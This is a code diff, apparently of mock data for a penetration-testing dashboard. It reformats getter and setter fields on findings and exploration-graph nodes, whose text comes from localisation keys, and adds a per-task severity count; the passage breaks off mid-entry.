+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_id: "t-shop-pay",
-    get task_description() { return swt("interface.m2437"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2437");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-23T15:00:00Z"),
   },
   // High-severity findings in the active external-to-internal assessment chain.
@@ -776,34 +1022,66 @@ export const findings: Finding[] = [
     vulnclass: "Hardcoded Credentials",
     severity: "high",
     status: "pending",
-    get summary() { return swt("interface.m2477"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2478"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2477");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2478");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "ig",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T20:36:00Z"),
   },
   {
     id: "f-12",
     assets: [assetRef(4)],
     vulnclass: "Deserialization RCE",
-    get name() { return swt("interface.m2479"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
+    get name() {
+      return swt("interface.m2479");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
     severity: "critical",
     status: "confirmed",
-    get report() { return swt("interface.m2480"); },
-    set report(value: string) { Object.defineProperty(this, "report", { value, writable: true, enumerable: true, configurable: true }); },
-    get summary() { return swt("interface.m2481"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2482"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get report() {
+      return swt("interface.m2480");
+    },
+    set report(value: string) {
+      Object.defineProperty(this, "report", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get summary() {
+      return swt("interface.m2481");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2482");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i7",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T15:40:00Z"),
   },
   {
@@ -812,14 +1090,26 @@ export const findings: Finding[] = [
     vulnclass: "Privilege Escalation",
     severity: "high",
     status: "pending",
-    get summary() { return swt("interface.m2483"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2484"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2483");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2484");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i8",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T16:20:00Z"),
   },
   {
@@ -828,14 +1118,26 @@ export const findings: Finding[] = [
     vulnclass: "Network Segmentation",
     severity: "medium",
     status: "pending",
-    get summary() { return swt("interface.m2485"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2486"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2485");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2486");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i9",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T21:00:00Z"),
   },
   {
@@ -844,14 +1146,26 @@ export const findings: Finding[] = [
     vulnclass: "Unauthenticated RCE",
     severity: "high",
     status: "pending",
-    get summary() { return swt("interface.m2487"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2488"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2487");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2488");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i11",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T21:50:00Z"),
   },
   {
@@ -860,37 +1174,76 @@ export const findings: Finding[] = [
     vulnclass: "Kerberoasting",
     severity: "high",
     status: "pending",
-    get summary() { return swt("interface.m2489"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2490"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2489");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2490");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i12",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T23:20:00Z"),
   },
   {
     id: "f-17",
     assets: [assetRef(20)],
     vulnclass: "Domain Compromise",
-    get name() { return swt("interface.m2491"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
+    get name() {
+      return swt("interface.m2491");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
     severity: "critical",
     status: "confirmed",
-    get report() { return swt("interface.m2492"); },
-    set report(value: string) { Object.defineProperty(this, "report", { value, writable: true, enumerable: true, configurable: true }); },
-    get summary() { return swt("interface.m2493"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2494"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get report() {
+      return swt("interface.m2492");
+    },
+    set report(value: string) {
+      Object.defineProperty(this, "report", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get summary() {
+      return swt("interface.m2493");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2494");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i13",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-26T00:20:00Z"),
   },
 ];
+
+// The task list counts the same findings that the findings page shows.
+for (const task of tasks) {
+  const own = findings.filter((finding) => finding.task_id === task.id);
+  const count = (severity: string) => own.filter((finding) => finding.severity === severity).length;
+  task.findings = { critical: count("critical"), high: count("high"), medium: count("medium"), low: count("low") };
+}
 
 // ── Exploration graph (active task) ──────────────────────────────────────────
 // Current model: root fact/state=origin renders as Start. JSON payloads use text for goals,
@@ -903,8 +1256,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "root",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2495"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2495");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "origin",
       origin: "system",
@@ -915,8 +1274,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g1",
       type: "goal",
-      payload: P({ get text() { return swt("interface.m2496"); },
-    set text(value: string) { Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get text() {
+          return swt("interface.m2496");
+        },
+        set text(value: string) {
+          Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 9,
       state: "met",
       origin: "goals",
@@ -925,8 +1290,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g2",
       type: "goal",
-      payload: P({ get text() { return swt("interface.m2497"); },
-    set text(value: string) { Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get text() {
+          return swt("interface.m2497");
+        },
+        set text(value: string) {
+          Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 8,
       state: "open",
       origin: "goals",
@@ -935,8 +1306,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g3",
       type: "goal",
-      payload: P({ get text() { return swt("interface.m2498"); },
-    set text(value: string) { Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get text() {
+          return swt("interface.m2498");
+        },
+        set text(value: string) {
+          Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 9,
       state: "met",
       origin: "goals",
@@ -945,8 +1322,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g4",
       type: "goal",
-      payload: P({ get text() { return swt("interface.m2499"); },
-    set text(value: string) { Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get text() {
+          return swt("interface.m2499");
+        },
+        set text(value: string) {
+          Object.defineProperty(this, "text", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 10,
       state: "met",
       origin: "goals",
@@ -957,8 +1340,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i1",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2500"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2500");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 6,
       state: "done",
       origin: "planner",
@@ -967,8 +1356,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i2",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2501"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2501");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -977,8 +1372,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i3",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2502"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2502");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -987,8 +1388,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i4",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2503"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2503");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -997,8 +1404,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i5",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2504"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2504");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -1007,8 +1420,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "ig",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2505"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2505");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 7,
       state: "done",
       origin: "planner",
@@ -1019,8 +1438,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i6",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2506"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2506");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 7,
       state: "done",
       origin: "planner",
@@ -1029,8 +1454,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i7",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2507"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2507");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -1039,8 +1470,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i8",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2508"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2508");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -1051,8 +1488,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i9",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2509"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2509");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -1061,8 +1504,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i10",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2510"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2510");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -1071,8 +1520,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i11",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2511"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2511");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -1081,8 +1536,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i12",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2512"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2512");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -1091,8 +1552,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i13",
       type: "intent",
-      payload: P({ get summary() { return swt("interface.m2513"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2513");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 10,
       state: "done",
       origin: "planner",
@@ -1103,8 +1570,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa1",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2514"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2514");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#1",
@@ -1113,8 +1586,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa2",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2515"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2515");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#4",
@@ -1123,8 +1602,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "faGit",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2516"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2516");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "workG",
@@ -1133,8 +1618,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "faCreds",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2517"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2517");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "workG",
@@ -1143,8 +1634,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa3",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2518"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2518");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#6",
@@ -1153,8 +1650,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa4",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2519"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2519");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#7",
@@ -1163,8 +1666,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa5",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2520"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2520");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#8",
@@ -1173,8 +1682,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa6",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2521"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2521");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#9",
@@ -1183,8 +1698,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa7",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2522"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2522");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#9",
@@ -1193,8 +1714,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa8",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2523"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2523");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#11",
@@ -1203,8 +1730,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa9",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2524"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2524");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#11",
@@ -1213,8 +1746,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa10",
       type: "fact",
-      payload: P({ get summary() { return swt("interface.m2525"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2525");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "open",
       origin: "work#12",
@@ -1225,8 +1764,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi1",
       type: "finding",
-      payload: P({ get summary() { return swt("interface.m2526"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2526");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#2",
@@ -1235,8 +1780,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi2",
       type: "finding",
-      payload: P({ get summary() { return swt("interface.m2527"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2527");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#4",
@@ -1245,8 +1796,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi3",
       type: "finding",
-      payload: P({ get summary() { return swt("interface.m2528"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2528");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#5",
@@ -1255,8 +1812,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiSrc",
       type: "finding",
-      payload: P({ get summary() { return swt("interface.m2529"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2529");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "confirmed",
       origin: "workG",
@@ -1265,8 +1828,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiRce",
       type: "finding",
-      payload: P({ get summary() { return swt("interface.m2530"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
+          return swt("interface.m2530");
+        },
+        set summary(value: string) {
+          Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+        },
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#7",
@@ -1275,8 +1844,14 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiPriv",
       type: "finding",
-      payload: P({ get summary() { return swt("interface.m2531"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } }),
+      payload: P({
+        get summary() {
